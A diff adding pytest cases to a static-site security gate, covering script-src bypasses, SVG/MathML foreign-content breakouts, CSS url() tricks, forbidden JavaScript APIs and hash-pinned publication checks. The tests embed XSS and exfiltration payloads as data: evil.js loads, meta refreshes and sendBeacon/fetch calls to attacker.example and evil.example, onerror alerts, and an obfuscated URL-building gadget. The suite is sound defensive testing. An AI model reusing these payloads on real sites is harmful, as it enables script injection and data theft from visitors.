@@ -63,6 +63,27 @@ def gate(root):
     bps.check_site(root, {REPORT: {INLINE_HASH}})
 
 
+def git(repo, *args):
+    return subprocess.run(
+        ["git", "-C", str(repo), "-c", "user.name=t", "-c", "user.email=t@example.invalid",
+         "-c", "commit.gpgsign=false", "-c", "core.hooksPath=/dev/null", *args],
+        check=True, capture_output=True, text=True,
+    ).stdout
+
+
+def commit_all(repo):
+    """Commit everything in `repo` (creating it if needed) and return the commit SHA."""
+    if not (repo / ".git").exists():
+        git(repo, "init", "-q")
+    git(repo, "add", "-A")
+    git(repo, "commit", "-q", "--allow-empty", "-m", "snapshot")
+    return git(repo, "rev-parse", "HEAD").strip()
+
+
+def snapshot(repo, commit, directory="evidence/study"):
+    return bps.snapshot_tree(repo, commit, directory)
+
+
 def test_clean_site_passes(site):
     gate(site)
 
@@ -262,7 +283,8 @@ def test_redact_home_paths(before, after):
 
 
 def test_publish_report_records_both_hashes_for_changed_files(tmp_path):
-    origin = tmp_path / "evidence/study"
+    repo = tmp_path / "research"
+    origin = repo / "evidence/study"
     origin.mkdir(parents=True)
     raw_html = f'<!doctype html><html lang="en"><meta charset="utf-8"><title>r</title><script>{INLINE}</script></html>'
     raw_json = '{"command": ["/Users/alice/repo/.venv/bin/python", "-m", "x"]}\n'
@@ -271,11 +293,12 @@ def test_publish_report_records_both_hashes_for_changed_files(tmp_path):
     (origin / "data_provenance.json").write_text(raw_json)
     (origin / "clean.json").write_text('{"ok": true}\n')
     (origin / "video.mp4").write_bytes(video)
+    commit = commit_all(repo)
     output = tmp_path / "site"
     (output / "assets").mkdir(parents=True)
     (output / "assets/favicon.svg").write_text('<svg xmlns="http://www.w3.org/2000/svg"></svg>\n')
 
-    records = {r["path"]: r for r in bps.publish_report(origin, output / "reports/r", output)}
+    records = {r["path"]: r for r in bps.publish_report(origin, output / "reports/r", output, snapshot(repo, commit))}
 
     def digest(data):
         return hashlib.sha256(data).hexdigest()
@@ -551,13 +574,15 @@ def test_js_lint_rules_fail(site, js):
 
 
 def test_publish_report_rejects_undecodable_text(tmp_path):
-    origin = tmp_path / "evidence/study"
+    repo = tmp_path / "research"
+    origin = repo / "evidence/study"
     origin.mkdir(parents=True)
     (origin / "index.html").write_bytes(b'<!doctype html><meta charset="utf-8"><!-- \xff --><script>1</script>')
+    commit = commit_all(repo)
     output = tmp_path / "site"
     output.mkdir()
     with pytest.raises(ValueError, match="not UTF-8"):
-        bps.publish_report(origin, output / "reports/r", output)
+        bps.publish_report(origin, output / "reports/r", output, snapshot(repo, commit))
 
 
 @pytest.mark.parametrize("html", [
@@ -568,3 +593,459 @@ def test_publish_report_rejects_undecodable_text(tmp_path):
 def test_injection_only_at_the_start_of_the_head(html):
     with pytest.raises(ValueError, match="must begin with <!doctype html>"):
         bps.inject_meta(html, set(), "favicon.svg")
+
+
+# Round 3: every bypass from the second review, plus the publication check
+# (pins, the research commit, files added outside the copy).
+
+EVIL_JS = "/other-site/evil.js"
+DECOY = '<a:b:script src="assets/site.js"></a:b:script>'
+RAW_TEXT = ["style", "title", "textarea", "xmp", "iframe", "noembed", "noframes"]
+
+
+@pytest.mark.parametrize("markup", [
+    f'<svg><script src="assets/site.js" href="{EVIL_JS}"></script></svg>',
+    f'<svg><script src="assets/site.js" xlink:href="{EVIL_JS}"></script></svg>',
+    f'<svg><script href="{EVIL_JS}"></script></svg>',
+    f'<svg><script xlink:href="{EVIL_JS}">{INLINE}</script></svg>',
+    f'<script href="{EVIL_JS}">{INLINE}</script>',
+])
+def test_script_href_is_a_load_source(site, markup):
+    (site / "index.html").write_text(page(body=markup, hashes=[INLINE_HASH]))
+    with pytest.raises(ValueError, match="href or xlink:href on <script>"):
+        bps.check_site(site, {"index.html": {INLINE_HASH}})
+
+
+@pytest.mark.parametrize("foreign", ["svg", "math"])
+@pytest.mark.parametrize("raw", RAW_TEXT + ["plaintext"])
+def test_raw_text_inside_foreign_content_fails(site, foreign, raw):
+    hidden = f"<p><script src={EVIL_JS}></script>"
+    (site / "index.html").write_text(page(body=f"{DECOY}<{foreign}><{raw}>{hidden}</{raw}></{foreign}>"))
+    with pytest.raises(ValueError, match="after an inline <svg> or <math>"):
+        gate(site)
+
+
+@pytest.mark.parametrize("decoy", [DECOY, '<a!:script src="assets/site.js"></a!:script>'])
+def test_namespaced_script_decoy_fails(site, decoy):
+    (site / "index.html").write_text(page(body=decoy))
+    with pytest.raises(ValueError, match="namespaced element"):
+        gate(site)
+
+
+def test_raw_script_counter_sees_any_prefix():
+    assert len(bps.SCRIPT_TAG.findall("<a:b:script> <a!:script> <x:y:z:SCRIPT/> <script>")) == 4
+
+
+@pytest.mark.parametrize("hidden", [
+    '<meta http-equiv=refresh content=0;url=https://attacker.example/>',
+    '<p><meta http-equiv="refresh" content="0;url=https://evil.example/">',
+    '<p><meta name="referrer" content="unsafe-url">',
+    '<p><link rel="preconnect" href="https://evil.example">',
+    '<img src=x onerror="alert(1)">',
+])
+@pytest.mark.parametrize("wrapper", ["<svg><style>{}</style></svg>", "<math><style>{}</style></math>",
+                                     "<svg><title>{}</title></svg>"])
+def test_markup_hidden_by_foreign_content_breakout_fails(site, hidden, wrapper):
+    (site / "index.html").write_text(page(body=wrapper.format(hidden)))
+    with pytest.raises(ValueError, match="after an inline <svg> or <math>"):
+        gate(site)
+
+
+def test_foreign_content_without_raw_text_passes(site):
+    (site / "index.html").write_text(page(body='<svg viewBox="0 0 4 4"><rect width="4" height="4"/></svg><p>x</p>'))
+    gate(site)
+
+
+@pytest.mark.parametrize("src, depth", [
+    (r"../../assets/x\..\..\..\other-site\y.js\z/../site.js", 2),
+    (r"..\..\other-site/evil.js", 2),
+    ("../../assets%2f..%2f..%2fother-site%2fsite.js", 2),
+    ("../../assets/site&#92;.js", 2),
+    ("/\tother-site/evil.js", 0),
+    ("assets/site.js\x0b", 0),
+    ("../../../site/assets/site.js", 2),  # the output directory is named site: leaves the URL prefix
+    ("../site/assets/site.js", 0),
+])
+def test_script_src_must_resolve_to_site_js_as_a_url(site, src, depth):
+    rel = REPORT if depth else "index.html"
+    (site / rel).write_text(page(body=f'<script src="{src}"></script>'))
+    with pytest.raises(ValueError, match="other than assets/site.js"):
+        bps.check_site(site, {})
+
+
+def test_report_page_may_load_site_js(site):
+    (site / REPORT).write_text(page(body='<script src="../../assets/site.js"></script>'))
+    bps.check_site(site, {})
+
+
+@pytest.mark.parametrize("markup, message", [
+    (f'<script xlink:src="assets/site.js" src="{EVIL_JS}"></script>', "namespaced attribute on <script>"),
+    (f'<script a:src="assets/site.js" src="{EVIL_JS}"></script>', "namespaced attribute on <script>"),
+    (f'<script src="{EVIL_JS}" x:src="assets/site.js"></script>', "namespaced attribute on <script>"),
+    (f'<script src="assets/site.js" src="{EVIL_JS}"></script>', "duplicate attribute on <script>"),
+    ('<link rel="icon" href="assets/favicon.svg" href="https://cdn.example.com/x">', "duplicate attribute on <link>"),
+    ('<meta name="referrer" content="unsafe-url" content="strict-origin-when-cross-origin">',
+     "duplicate attribute on <meta>"),
+])
+def test_namespaced_or_duplicate_load_attributes_fail(site, markup, message):
+    (site / "index.html").write_text(page(body=markup))
+    with pytest.raises(ValueError, match=message):
+        gate(site)
+
+
+SVG_ATTR = '<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink">{}</svg>'
+EXT = "https://evil.example"
+
+
+@pytest.mark.parametrize("element", [
+    f'<rect fill="url({EXT}/p.svg#g)"/>',
+    f'<rect stroke="url({EXT}/p.svg#g)"/>',
+    f'<rect mask="url({EXT}/m.svg#m)"/>',
+    f'<rect clip-path="url({EXT}/c.svg#c)"/>',
+    f'<rect filter="url({EXT}/f.svg#f)"/>',
+    f'<path d="M0 0L9 9" marker-start="url({EXT}/k.svg#k)"/>',
+    f'<path marker-end="url(\'{EXT}/k.svg#k\')"/>',
+    f'<rect cursor="url({EXT}/c.png), auto"/>',
+    f'<rect fill="u\\72l({EXT}/p.svg#g)"/>',
+    f'<rect data-x="url({EXT}/p.svg)"/>',
+])
+@pytest.mark.parametrize("where", ["svg file", "inline svg"])
+def test_url_in_svg_presentation_attributes_fails(site, element, where):
+    if where == "svg file":
+        (site / "assets/favicon.svg").write_text(SVG_ATTR.format(element))
+    else:
+        (site / "index.html").write_text(page(body=f"<svg>{element}</svg>"))
+    with pytest.raises(ValueError, match="CSS url\\(\\) with a scheme or host"):
+        gate(site)
+
+
+def test_same_document_url_references_stay_allowed(site):
+    (site / "assets/favicon.svg").write_text(SVG_ATTR.format(
+        '<defs><linearGradient id="g"/><marker id="m"/></defs>'
+        '<rect fill="url(#g)" stroke="url(\'#g\')" marker-end="url(#m)" mask="url(#g)"/>'))
+    gate(site)
+
+
+@pytest.mark.parametrize("element", [
+    f'<linearGradient id="g" href="{EXT}/g.svg#g"/>',
+    f'<radialGradient id="g" xlink:href="{EXT}/g.svg#g"/>',
+    f'<pattern id="p" xlink:href="{EXT}/g.svg#p"/>',
+    f'<filter id="f" href="{EXT}/g.svg#f"/>',
+    f'<text><textPath href="{EXT}/t.svg#p">x</textPath></text>',
+    f'<mpath href="{EXT}/t.svg#p"/>',
+    f'<cursor xlink:href="{EXT}/c.png"/>',
+    f'<font-face><font-face-src><font-face-uri xlink:href="{EXT}/f.svg#f"/></font-face-src></font-face>',
+    f'<g href="{EXT}/x.svg"/>',
+])
+def test_svg_href_on_any_element_but_a_fails(site, element):
+    (site / "assets/favicon.svg").write_text(SVG_ATTR.format(element))
+    with pytest.raises(ValueError, match="scheme or host"):
+        gate(site)
+
+
+@pytest.mark.parametrize("href", ["data:text/html,&lt;script&gt;alert(1)&lt;/script&gt;",
+                                  "data:image/svg+xml,&lt;svg onload=%22alert(1)%22/&gt;"])
+def test_svg_data_links_fail(site, href):
+    (site / "assets/favicon.svg").write_text(SVG_ATTR.format(f'<a href="{href}"><text>x</text></a>'))
+    with pytest.raises(ValueError, match="data: URL"):
+        gate(site)
+
+
+COMMENT_TRICKS = [
+    'text{font-family:"/*"}@font-face{font-family:q;src:url(https://evil.example/f.woff)}.z{content:"*/"}',
+    ".a{x:\\/*}rect{cursor:url(https://evil.example/c.png),auto}.b{y:*/}",
+    "a{font-family:'/*'} b{background:url(https://evil.example/b.png)} c{content:'*/'}",
+    '@import "https:\\\n//evil.example/a.css";',
+]
+
+
+@pytest.mark.parametrize("css", COMMENT_TRICKS)
+@pytest.mark.parametrize("where", ["css file", "svg style", "svg cdata"])
+def test_css_comment_stripping_is_token_aware(site, css, where):
+    if where == "css file":
+        (site / "assets/site.css").write_text(css)
+    elif where == "svg style":
+        (site / "assets/favicon.svg").write_text(SVG_ATTR.format(f"<style>{css}</style>"))
+    else:
+        (site / "assets/favicon.svg").write_text(SVG_ATTR.format(f"<style><![CDATA[{css}]]></style>"))
+    with pytest.raises(ValueError, match="CSS"):
+        gate(site)
+
+
+def test_strip_css_comments():
+    assert bps.strip_css_comments('a/* x */b"/*"c\\/*d*/') == 'ab"/*"c\\/*d*/'
+
+
+@pytest.mark.parametrize("js", [
+    "indexedDB.open('x').onsuccess = function(){};",
+    "self.indexedDB.deleteDatabase('pagefind');",
+    "caches.open('x').then(function(c){ return c.keys(); });",
+    "cookieStore.set({name:'ks-theme', value:'dark', path:'/'});",
+    "for (let i=0;i<40;i++) cookieStore.set({name:'k'+i, value:'x'.repeat(4000), path:'/'});",
+    "navigator.storage.estimate();",
+    "navigator.storage.getDirectory();",
+    "new BroadcastChannel('ks').onmessage = e => {};",
+    "new MessageChannel();",
+    "new SharedWorker('assets/site.js');",
+    "Reflect.construct(Worker, ['assets/site.js']);",
+    "new WebSocket('wss://api.example.com/');",
+    "new EventSource('/x');",
+    "navigator.sendBeacon('/x', 'y');",
+    "window.open('https://evil.example/');",
+    "open('https://evil.example/');",
+    "document.domain = 'github.io';",
+    "document['domain'] = 'github.io';",
+    "Function('alert(1)')();",
+    "Reflect.construct(Function, ['alert(1)'])();",
+    "(()=>{})['constructor']('alert(1)')();",
+    "var s='alert(1)'; setTimeout(s);",
+    "setInterval(code, 10);",
+    "location = 'https://evil.example/';",
+    "location.assign('https://evil.example/');",
+    "location.href = 'https://evil.example/';",
+    "top['location'] = 'https://evil.example/';",
+    "opener.document.body.textContent = 'x';",
+    "parent.postMessage;",
+    "document.body.setHTMLUnsafe('<img src=x>');",
+    "document.body.append(document.createRange().createContextualFragment('<b>x</b>'));",
+    "new DOMParser().parseFromString('<b>x</b>','text/html');",
+    "document.querySelector('iframe').srcdoc = 'x';",
+    "var s=document.createElement('script'); s.src='x.json'; document.head.append(s);",
+    "navigation.navigate('https://evil.example/');",
+    "history.pushState(null, '', '/');",
+    "new RTCPeerConnection({iceServers:[{urls:'stun:evil.example'}]});",
+])
+def test_js_storage_messaging_and_code_apis_fail(site, js):
+    (site / "assets/site.js").write_text(js + "\n")
+    with pytest.raises(ValueError, match="forbidden in served JavaScript|forbidden API"):
+        gate(site)
+
+
+@pytest.mark.parametrize("js", [
+    "setTimeout(() => update(), 10); setTimeout(function () {}, 1); setInterval(async () => {}, 5);",
+    "setTimeout(x => x, 1); el.href = `reports/${slug}/`; rect.top.toFixed(1);",
+])
+def test_js_rules_allow_ordinary_code(site, js):
+    (site / "assets/site.js").write_text(js + "\n")
+    gate(site)
+
+
+@pytest.mark.parametrize("name, data", [
+    ("reports/r/u.json", '{"p": "\\u002fUsers\\u002fsomeone\\u002fx"}\n'),
+    ("reports/r/v.mp4", b"\x00\x00\x00\x18ftypisom" + b"\x00" * 64 + b"/Users/someone/clip.mov"),
+    ("reports/r/p.png", b"\x89PNG\r\n\x1a\n" + b"tEXtsource\x00/home/someone/x.png"),
+])
+def test_encoded_and_binary_home_paths_fail(site, name, data):
+    path = site / name
+    path.write_bytes(data if isinstance(data, bytes) else data.encode())
+    with pytest.raises(ValueError, match="/Users/ or /home/"):
+        gate(site)
+
+
+def test_html_entity_home_path_fails(site):
+    (site / "index.html").write_text(page(body="<p>&#47;Users&#47;someone&#47;x</p>"))
+    with pytest.raises(ValueError, match="/Users/ or /home/"):
+        gate(site)
+
+
+# The publication check: pinned hub files, recorded report files, nothing else.
+
+def artifact(root):
+    """Pins and report records that describe `root` exactly as it is now."""
+    pins, records = {}, []
+    for file in sorted(root.rglob("*")):
+        rel = file.relative_to(root).as_posix()
+        if not file.is_file() or rel in bps.GENERATED or rel in bps.ALLOWED_DOTFILES:
+            continue
+        digest = hashlib.sha256(file.read_bytes()).hexdigest()
+        if rel.startswith("reports/"):
+            records.append({"path": rel, "sha256": digest, "bytes": file.stat().st_size})
+        else:
+            pins[rel] = digest
+    return pins, records
+
+
+def test_accounted_site_passes_the_publication_check(site):
+    bps.check_artifact(site, *reversed(artifact(site)))
+
+
+GADGET = 'window.x = typeof localStorage; var u = "ht" + "tps:/" + "/attacker.example/?"; 0 && (location = u);\n'
+COMPUTED = [
+    "self['local\\x53torage'].setItem('ks-theme','dark');",
+    "globalThis['local'+'Storage'].clear();",
+    "navigator['send'+'Beacon']('https://evil.example', 'x');",
+    "window['fe'+'tch']('https://evil.example');",
+    "new Image().src = 'https://evil.example/p.png';",
+]
+
+
+@pytest.mark.parametrize("js", COMPUTED)
+def test_edited_hub_script_fails_its_pin(site, js):
+    pins, records = artifact(site)
+    (site / "assets/site.js").write_text(js + "\n")
+    gate(site)  # computed access is beyond a pattern scan; the pin is what stops it
+    with pytest.raises(ValueError, match="assets/site.js: sha256 .* does not match its pin.*update the pin"):
+        bps.check_artifact(site, records, pins)
+
+
+@pytest.mark.parametrize("name", ["index.html", "assets/site.css", "assets/favicon.svg"])
+def test_edited_hub_file_fails_its_pin(site, name):
+    pins, records = artifact(site)
+    (site / name).write_bytes((site / name).read_bytes() + b"\n")
+    with pytest.raises(ValueError, match=f"{name}: sha256 .* does not match its pin"):
+        bps.check_artifact(site, records, pins)
+
+
+@pytest.mark.parametrize("name, data", [
+    ("assets/extra.css", "body{}\n"),
+    ("other.html", page()),
+    ("reports/r/notes.md", GADGET),
+    ("reports/r/data2.json", GADGET),
+    ("reports/r/steps.jsonl", GADGET),
+    ("reports/r/tool.py", "#!/usr/bin/env python3\n" + GADGET),
+    ("reports/r/extra.css", "/*/ body{color:red} /*/\n" + GADGET),
+    ("reports/r/poly.py", '1 // 1; """\nalert(document.domain)\n//"""\n'),
+    ("reports/r/clip.mp4", b"//xxftyp\n" + GADGET.encode()),
+])
+def test_unaccounted_served_file_fails(site, name, data):
+    """Files added outside the copy, including the data-file script gadgets (no nosniff on Pages)."""
+    pins, records = artifact(site)
+    (site / name).write_bytes(data if isinstance(data, bytes) else data.encode())
+    with pytest.raises(ValueError, match=f"{name}: neither pinned hub content nor a report file"):
+        bps.check_artifact(site, records, pins)
+
+
+@pytest.mark.parametrize("name", ["reports/r/data.json", REPORT, "reports/r/v.mp4"])
+def test_recorded_report_file_changed_after_the_copy_fails(site, name):
+    pins, records = artifact(site)
+    (site / name).write_bytes((site / name).read_bytes() + b"\n")
+    with pytest.raises(ValueError, match=f"{name}: bytes differ from those recorded"):
+        bps.check_artifact(site, records, pins)
+
+
+def test_pinned_file_that_is_not_served_fails(site):
+    pins, records = artifact(site)
+    pins["assets/gone.css"] = "0" * 64
+    with pytest.raises(ValueError, match="assets/gone.css: pinned .* but not served"):
+        bps.check_artifact(site, records, pins)
+
+
+def test_recorded_file_that_is_not_served_fails(site):
+    pins, records = artifact(site)
+    (site / "reports/r/data.json").unlink()
+    with pytest.raises(ValueError, match="reports/r/data.json: recorded in provenance.json but not served"):
+        bps.check_artifact(site, records, pins)
+
+
+def test_generated_files_must_be_json(site):
+    pins, records = artifact(site)
+    (site / "project-data.json").write_text(GADGET)
+    with pytest.raises(ValueError, match="project-data.json: file written by the build is not valid JSON"):
+        bps.check_artifact(site, records, pins)
+
+
+def test_symlink_in_output_fails_the_publication_check(site):
+    pins, records = artifact(site)
+    (site / "reports/r/l.json").symlink_to(site / "project-data.json")
+    with pytest.raises(ValueError, match="not a regular file"):
+        bps.check_artifact(site, records, pins)
+
+
+def test_committed_pins_cover_exactly_the_hub_files():
+    pins = bps.load_pins(REPO / bps.PINS_FILE)
+    hub = {name: REPO / "docs" / name for name in bps.HUB_PAGES}
+    hub.update({f"assets/{p.relative_to(REPO / 'docs/assets').as_posix()}": p
+                for p in (REPO / "docs/assets").rglob("*") if p.is_file()})
+    assert set(pins) == set(hub), "every file the build copies from docs/ needs a pin, and no other"
+    for rel, path in hub.items():
+        digest = hashlib.sha256(path.read_bytes()).hexdigest()
+        assert pins[rel] == digest, f"{rel} changed to {digest}: review it, then update its pin in {bps.PINS_FILE}"
+
+
+@pytest.mark.parametrize("pin", [{"../x": "0" * 64}, {"reports/r/x": "0" * 64}, {"a": "xyz"}, {"/a": "0" * 64}])
+def test_bad_pins_are_rejected(tmp_path, pin):
+    (tmp_path / "pins.json").write_text(json.dumps({"sha256": pin}))
+    with pytest.raises(ValueError, match="bad pin"):
+        bps.load_pins(tmp_path / "pins.json")
+
+
+# Report files must be the blobs of the pinned research commit.
+
+def research_repo(tmp_path):
+    repo = tmp_path / "research"
+    origin = repo / "evidence/study"
+    origin.mkdir(parents=True)
+    (origin / "index.html").write_text('<!doctype html><html><meta charset="utf-8"><title>r</title></html>\n')
+    (origin / "data.json").write_text('{"ok": true}\n')
+    output = tmp_path / "site"
+    (output / "assets").mkdir(parents=True)
+    return repo, origin, output
+
+
+def test_untracked_file_in_the_report_source_fails(tmp_path):
+    repo, origin, output = research_repo(tmp_path)
+    commit = commit_all(repo)
+    (origin / "gadget.py").write_text(GADGET)
+    with pytest.raises(ValueError, match="gadget.py: not a regular file in the research commit"):
+        bps.publish_report(origin, output / "reports/r", output, snapshot(repo, commit))
+
+
+def test_edited_report_file_in_the_checkout_fails(tmp_path):
+    repo, origin, output = research_repo(tmp_path)
+    commit = commit_all(repo)
+    (origin / "data.json").write_text('{"ok": true}\n' + GADGET)
+    with pytest.raises(ValueError, match="data.json: bytes differ from the blob in the research commit"):
+        bps.publish_report(origin, output / "reports/r", output, snapshot(repo, commit))
+
+
+def test_checkout_time_conversion_fails(tmp_path):
+    """A .gitattributes eol=crlf in the snapshot makes the checkout differ from the blobs."""
+    repo, origin, output = research_repo(tmp_path)
+    (repo / ".gitattributes").write_text("*.json text eol=crlf\n*.html text eol=crlf\n")
+    commit = commit_all(repo)
+    for file in origin.iterdir():
+        file.unlink()
+    git(repo, "checkout", "--", ".")
+    assert b"\r\n" in (origin / "data.json").read_bytes()
+    with pytest.raises(ValueError, match="bytes differ from the blob in the research commit"):
+        bps.publish_report(origin, output / "reports/r", output, snapshot(repo, commit))
+
+
+def test_report_file_missing_from_the_checkout_fails(tmp_path):
+    repo, origin, output = research_repo(tmp_path)
+    commit = commit_all(repo)
+    (origin / "data.json").unlink()
+    with pytest.raises(ValueError, match="missing from the checkout"):
+        bps.publish_report(origin, output / "reports/r", output, snapshot(repo, commit))
+
+
+def test_symlinked_report_directory_fails(tmp_path):
+    repo, origin, output = research_repo(tmp_path)
+    outside = tmp_path / "outside_report"
+    outside.mkdir()
+    (outside / "index.html").write_text('<!doctype html><html><meta charset="utf-8"></html>\n')
+    (repo / "evidence/linked").symlink_to(outside, target_is_directory=True)
+    commit = commit_all(repo)
+    with pytest.raises(ValueError, match="must not contain symlinks"):
+        bps.publish_report(repo / "evidence/linked", output / "reports/l", output,
+                           snapshot(repo, commit, "evidence/linked"))
+    with pytest.raises(ValueError, match="passes a symlink"):
+        bps.report_origin(repo, "linked", "evidence")
+
+
+def test_symlinked_parent_directory_fails(tmp_path):
+    repo, origin, output = research_repo(tmp_path)
+    real = tmp_path / "elsewhere"
+    (real / "study").mkdir(parents=True)
+    (real / "study/index.html").write_text("x\n")
+    (repo / "alias").symlink_to(real, target_is_directory=True)
+    with pytest.raises(ValueError, match="passes a symlink"):
+        bps.report_origin(repo, "study", "alias")
+
+
+def test_symlink_inside_a_report_fails_even_if_committed(tmp_path):
+    repo, origin, output = research_repo(tmp_path)
+    (origin / "link.json").symlink_to("data.json")
+    commit = commit_all(repo)
+    with pytest.raises(ValueError, match="must not contain symlinks"):
+        bps.publish_report(origin, output / "reports/r", output, snapshot(repo, commit))
